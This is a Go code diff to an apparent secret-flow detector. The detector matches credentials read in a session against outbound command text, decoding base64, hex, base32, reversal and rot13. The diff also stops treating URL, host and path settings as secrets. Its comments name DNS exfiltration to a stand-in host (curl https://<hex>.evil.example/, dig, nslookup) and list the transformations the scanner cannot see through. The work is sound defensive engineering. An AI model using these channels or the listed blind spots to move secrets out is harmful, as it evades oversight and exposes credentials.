@@ -36,17 +36,30 @@ import (
 // escapes decoded, and under one or two layers of base64 (standard or
 // URL-safe alphabet, with or without padding) or hex, each layer holding
 // the value alone or text with the value in it (a line, the whole file);
-// in host labels also under base32. As written means as a whole word or a
+// in host labels also under base32; and reversed or in rot13 (letters
+// rotated by 13) as a whole word or host label of its own, not inside an
+// encoding. As written means as a whole word or a
 // whole piece between the punctuation the scan cuts at; a value that holds
 // '=' or ':' itself (base64 padding, "user:password") is looked for where
 // such a value travels (see params), and one that holds a space, a quote
 // or shell punctuation is found only encoded whole. It does not find a
-// value that was reversed, rotated, compressed, encrypted, changed in
-// case, split over several words or parameters, glued to other text, or
+// value that was rotated in any other way, compressed, encrypted, changed
+// in case, split over several words or parameters, glued to other text,
+// reversed or rotated and then encoded (or the other way round), or
 // encoded in any other way or more than twice; and since the fingerprints
 // are taken from the output of the credential read as written, it does
-// not find a part of a value, or a value whose transformed form the
-// session produced with an earlier command and then pasted.
+// not find a part of a value, or a value that an earlier command of the
+// session transformed in one of those other ways and that was then pasted
+// (a reversed or rot13 value pasted is found, since those forms are
+// looked for in the outbound text itself).
+//
+// A setting whose value says where something is (a URL, a host name or
+// address with a port or path, a file path; see location) is not a
+// credential, whatever its name: OAUTH_TOKEN_URL, SSL_KEY_FILE and
+// SESSION_COOKIE_DOMAIN are used in ordinary requests to that place. Only
+// the credential in such a value is remembered: the password or token of
+// a URL's userinfo, or the whole value when a part of it reads as
+// generated.
 //
 // Host names are a channel of their own (DNS exfiltration: curl
 // https://<hex>.evil.example/, dig, nslookup, ping). Every dotted name in
@@ -189,9 +202,124 @@ func (c *secretCollector) pair(name, v string) {
 	if strings.ContainsAny(v, " \t\r\n") {
 		return
 	}
-	if named := secretName(name); named || classify.Entropy(v) >= minValueEntropy {
+	named := secretName(name)
+	if location(name, v, named) {
+		return
+	}
+	if named || classify.Entropy(v) >= minValueEntropy {
 		c.add(v, "env_value", !named)
 	}
+}
+
+// locationNameParts are the words of a setting's name that say its value
+// is a host.
+var locationNameParts = []string{"URL", "URI", "HOST", "DOMAIN", "ENDPOINT", "ADDR", "SERVER", "ORIGIN"}
+
+// location reports whether a setting's value says where something is
+// rather than holding a credential: a URL, a host name or address with a
+// port or a path, a file path, or a bare host name (under a secret-like
+// name only when the name says it is a host: SESSION_COOKIE_DOMAIN, not a
+// dotted pass phrase under SESSION_SECRET). Such a value travels in
+// ordinary requests to that place (a request to the token URL, --key with
+// the key file's path, a request to the cookie domain), so remembering it
+// for a secret-like word in its name (TOKEN in OAUTH_TOKEN_URL, KEY in
+// SSL_KEY_FILE) made those requests secret flow. A credential in it is
+// still found: the password or token of a URL's userinfo by
+// classify.FindSecrets, which reads the same text, and a value with a part
+// that reads as generated (a password in the userinfo, the token in a
+// webhook's path, a random string that starts with '/') is not a location
+// and is remembered whole, as before.
+func location(name, v string, named bool) bool {
+	if len(v) > 2048 {
+		return false
+	}
+	switch {
+	case urlShaped(v), pathShaped(v):
+	case hostShaped(v):
+		if !strings.ContainsAny(v, ":/") && named && !nameSays(name, locationNameParts) {
+			return false
+		}
+	default:
+		return false
+	}
+	gen := false
+	fields(v, sepLocation, func(p string) {
+		gen = gen || generatedPart(p)
+	})
+	return !gen
+}
+
+// sepLocation cuts a location into the parts generatedPart looks at.
+var sepLocation = sepTable("/\\?&=#;:@.,")
+
+func nameSays(name string, words []string) bool {
+	u := strings.ToUpper(name)
+	for _, w := range words {
+		if strings.Contains(u, w) {
+			return true
+		}
+	}
+	return false
+}
+
+// urlShaped reports whether s starts with a URL scheme and "://".
+func urlShaped(s string) bool {
+	i := strings.Index(s, "://")
+	return i > 0 && isScheme(s[:i]) && len(s) > i+3
+}
+
+// pathShaped reports whether s is a file path: absolute, relative to the
+// home or working directory, or with a Windows drive or share, written
+// only with the characters of path names. Base64 ('+', '=') and anything
+// with query or shell punctuation is not.
+func pathShaped(s string) bool {
+	rest := s
+	switch {
+	case strings.HasPrefix(s, "~/"), strings.HasPrefix(s, "./"):
+		rest = s[2:]
+	case strings.HasPrefix(s, "../"):
+		rest = s[3:]
+	case strings.HasPrefix(s, `\\`):
+		rest = s[2:]
+	case strings.HasPrefix(s, "/") && !strings.HasPrefix(s, "//"):
+		rest = s[1:]
+	case len(s) > 3 && (s[0]|0x20) >= 'a' && (s[0]|0x20) <= 'z' && s[1] == ':' && (s[2] == '/' || s[2] == '\\'):
+		rest = s[3:]
+	default:
+		return false
+	}
+	if rest == "" {
+		return false
+	}
+	for i := 0; i < len(rest); i++ {
+		c := rest[i]
+		if !(c >= 'a' && c <= 'z' || c >= 'A' && c <= 'Z' || c >= '0' && c <= '9' || strings.IndexByte("._-~/\\", c) >= 0) {
+			return false
+		}
+	}
+	return true
+}
+
+// generatedPart reports whether a part of a location reads as a generated
+// credential rather than a name: at least 16 characters with letters and
+// digits and the entropy of random text, or 20 with both cases and more.
+func generatedPart(p string) bool {
+	if len(p) < 16 {
+		return false
+	}
+	var digit, upper, lower bool
+	for i := 0; i < len(p); i++ {
+		switch c := p[i]; {
+		case c >= '0' && c <= '9':
+			digit = true
+		case c >= 'A' && c <= 'Z':
+			upper = true
+		case c >= 'a' && c <= 'z':
+			lower = true
+		}
+	}
+	e := classify.Entropy(p)
+	return digit && (upper || lower) && e >= minValueEntropy || len(p) >= 20 && upper && lower && e >= 3.5
 }
 
 // text reads plain text: at most maxSecretText bytes of it, head and tail.
@@ -513,6 +641,7 @@ func (s *sessionState) secretFlowHits(ev *event.Event, stop func() bool, collect
 	}
 	sc.match = func(c string, weakToo bool) { look(c, c, weakToo) }
 	sc.bare = look
+	sc.as = look
 	// Shortest first: a value hidden behind a long padding string is
 	// reached before the padding spends the byte budget.
 	sort.SliceStable(texts, func(i, j int) bool { return len(texts[i]) < len(texts[j]) })
@@ -633,7 +762,10 @@ type flowScan struct {
 	// bare, when set, is called with a candidate that could be a
 	// remembered value written without its base64 padding, and with the
 	// padding put back (see consider).
-	bare      func(c, padded string, weakToo bool)
+	bare func(c, padded string, weakToo bool)
+	// as, when set, is called with a candidate and a transform of it that
+	// could be a remembered value (see transforms).
+	as        func(c, value string, weakToo bool)
 	exhausted bool
 	// work counts the steps charged so far; stop, when set, is polled
 	// every flowClockEvery steps (at clockAt) and ends the scan.
@@ -813,6 +945,36 @@ func (sc *flowScan) params(tok string) {
 		if i := strings.LastIndexByte(auth, '@'); i > 0 {
 			sc.consider(auth[:i], candParam)
 		}
+	}
+}
+
+// transforms fingerprints a word of the outbound text, or a host label or
+// run of labels, as the reverse and the rot13 of what it would be: the two
+// transformations a one-line command applies most often (rev; tr
+// A-Za-z N-ZA-Mn-za-m), which give text of the value's own length. They
+// are not looked for inside a decoding, nor combined with one; any other
+// transformation is not undone.
+func (sc *flowScan) transforms(c string, weakToo bool) {
+	b := []byte(c)
+	for i, j := 0, len(b)-1; i < j; i, j = i+1, j-1 {
+		b[i], b[j] = b[j], b[i]
+	}
+	if r := string(b); r != c {
+		sc.as(c, r, weakToo)
+	}
+	changed := false
+	for i := 0; i < len(c); i++ {
+		switch x := c[i]; {
+		case x >= 'a' && x <= 'z':
+			b[i], changed = 'a'+(x-'a'+13)%26, true
+		case x >= 'A' && x <= 'Z':
+			b[i], changed = 'A'+(x-'A'+13)%26, true
+		default:
+			b[i] = x
+		}
+	}
+	if changed {
+		sc.as(c, string(b), weakToo)
 	}
 }
 
@@ -1085,6 +1247,12 @@ func (sc *flowScan) consider(c string, mode candMode) {
 				return
 			}
 			sc.match(c, todo&seenAll != 0)
+			if sc.as != nil && (mode == candToken || mode == candLabel) {
+				if !sc.step(2 * (costFingerprint + len(c)>>2)) {
+					return
+				}
+				sc.transforms(c, todo&seenAll != 0)
+			}
 		}
 		// A value that ends in base64 padding travels without it: '='
 		// is a separator of this scan, so after "k=", in a path segment
